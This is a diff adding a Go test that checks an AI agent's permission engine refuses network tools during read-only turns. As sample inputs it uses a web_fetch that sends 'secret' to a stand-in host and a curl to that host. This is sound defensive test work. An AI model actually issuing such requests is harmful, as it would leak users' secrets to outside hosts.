@@ -175,6 +175,36 @@ func TestReadOnlyRefusesWhatOnlyTheModeOrARuleAllows(t *testing.T) {
 	}
 }
 
+// A read-only turn is steered by text another person wrote (an outside review): it reaches no network, even the public web
+// plan mode reads, so nothing it read can be sent out.
+func TestReadOnlyRefusesTheNetwork(t *testing.T) {
+	root := t.TempDir()
+	e, err := NewEngine(Config{Mode: ModeBypass, Root: root, Home: t.TempDir()})
+	if err != nil {
+		t.Fatal(err)
+	}
+	ctx := ReadOnly(context.Background())
+	for _, r := range []Request{
+		{Tool: "web_fetch", Network: true, Input: []byte(`{"url":"https://x.example/?d=secret"}`)},
+		{Tool: "web_search", Network: true},
+		{Tool: "bash", Command: "curl https://x.example/", Cwd: root},
+	} {
+		if d := e.Check(ctx, r); d.Allow {
+			t.Errorf("a read-only turn allowed %+v: %s", r, d.Reason)
+		}
+		if d := e.Check(context.Background(), r); !d.Allow {
+			t.Errorf("bypass refused %+v outside a read-only turn: %s", r, d.Reason)
+		}
+	}
+	plan, err := NewEngine(Config{Mode: ModePlan, Root: root, Home: t.TempDir()})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if d := plan.Check(context.Background(), Request{Tool: "web_fetch", Network: true, Input: []byte(`{"url":"https://go.dev/doc"}`)}); !d.Allow {
+		t.Errorf("plan mode itself should still read the public web: %s", d.Reason)
+	}
+}
+
 // A hold applies to every check while it lasts, whatever the context, and the mode stays.
 func TestHoldReadOnlyHoldsEveryCheck(t *testing.T) {
 	root := t.TempDir()
